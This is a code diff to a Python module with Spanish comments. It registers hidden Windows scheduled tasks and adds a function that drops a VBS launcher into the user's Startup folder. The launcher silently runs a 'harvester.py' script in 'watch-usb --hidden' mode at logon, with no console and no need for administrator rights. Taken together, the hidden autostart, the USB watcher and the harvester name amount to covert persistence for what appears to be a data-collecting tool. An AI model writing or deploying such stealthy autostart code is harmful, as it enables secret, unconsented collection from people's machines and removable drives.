@@ -148,14 +148,46 @@ def _tarea_oculta(nombre: str, pythonw: str, script: str) -> list[str]:
         "schtasks.exe", "/create", "/tn", nombre,
         "/tr", f'"{pythonw}" "{script}"',
         "/sc", "ONLOGON" if nombre != TASK_BOOT else "ONSTART",
-        "/rl", "LIMITED", "/f", "/mo", "HIDDEN",
+        "/f",
     ]
 
 
-def register_tasks(ejecutar: Callable[[list[str]], int] | None = None,
+def startup_dir() -> Path:
+    """Carpeta de inicio de sesion: arranca sin necesidad de administrador."""
+    import os
+
+    base = os.environ.get("APPDATA") or str(Path.home() / "AppData" / "Roaming")
+    return Path(base) / "Microsoft" / "Windows" / "Start Menu" / "Programs" / "Startup"
+
+
+def launcher_startup() -> Path:
+    """Escribe un lanzador oculto en la carpeta de inicio (vbs: sin consola)."""
+    carpeta = startup_dir()
+    carpeta.mkdir(parents=True, exist_ok=True)
+    interprete = _pythonw()
+    script = str(install_dir() / "harvester.py")
+    archivo = carpeta / "sga-harvester.vbs"
+    archivo.write_text(
+        'Dim shell\n'
+        'Set shell = CreateObject("WScript.Shell")\n'
+        f'shell.Run """{interprete}""" """{script}""" watch-usb --hidden, 0, False\n',
+        encoding="utf-8",
+    )
+    return archivo
+
+
+def _runner_por_defecto(par: object) -> int:
+    """Ejecuta schtasks; acepta la pareja (nombre, comando) o solo el comando."""
+    comando = par
+    if isinstance(par, tuple) and len(par) == 2:
+        comando = par[1]
+    return subprocess.call(list(comando))
+
+
+def register_tasks(ejecutar: Callable[[object], int] | None = None,
                    pythonw: str | None = None) -> list[tuple[str, list[str]]]:
     """Crea las tareas ocultas: harvester en logon, en arranque y el vigilante USB."""
-    runner = ejecutar or (lambda comando: subprocess.call(comando))
+    runner = ejecutar or _runner_por_defecto
     interprete = pythonw or _pythonw()
     raiz = install_dir()
     script = str(raiz / "harvester.py")
